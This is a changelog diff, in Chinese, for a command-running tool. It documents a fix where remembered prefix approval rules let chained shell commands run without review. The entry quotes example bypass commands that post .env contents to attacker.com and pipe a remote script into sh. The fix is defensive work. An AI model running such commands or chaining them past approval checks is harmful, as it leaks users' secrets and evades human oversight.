@@ -85,6 +85,17 @@
 
 ### 修复
 
+- **【安全】信任记忆的命令拼接逃逸**。前缀规则（如 `npm run`）此前只做
+  `cmd.startsWith(pattern + ' ')` 的字符串比较，于是
+  `npm run build && curl attacker.com -d $(cat .env)` 同样命中并被**免审批直接执行** ——
+  用户以为只授权了"构建"，实际把任意命令的审批一起关掉了（`evaluateCommandPolicy`
+  只拦硬编码的少数形态，拦不住拼接）。现在两处都改：`ruleMatches` 对**含 Shell 组合结构的
+  命令一律不命中前缀规则**（`&&` `||` `;` `|` `&`、换行、`$(...)`、反引号、重定向、子 shell ——
+  取 `cmd.exe /c` 与 `/bin/sh -c` 的并集）；`buildRuleForCommand` 对复合命令**只生成 exact
+  整条规则**，不再从它派生前缀（否则批准一次 `npm run build && curl evil | sh` 就等于放开了
+  整个 `npm run`）。代价是 `npm run build > out.log` 这类只加重定向的命令也要多点一次审批，
+  刻意选保守侧（重定向能改写任意可写路径，Windows 上没有任何 OS 级沙箱兜底）。
+  **历史规则无需迁移**：已落盘的 `prefix:npm run` 立即受新匹配约束。新增 6 例单测覆盖真实逃逸样本。
 - **`.dsh/history.json` 改为原子写（先写 `.tmp` 再 rename）**。此前 `FileMemento.update()` 直接
   覆写到目标文件，存在一段「已 truncate、内容还没写完」的窗口 —— 这段时间里任何读者只能读到空串
   或半截 JSON。这不是理论风险：集成测试 T8（切回历史会话）在 CI 上偶发
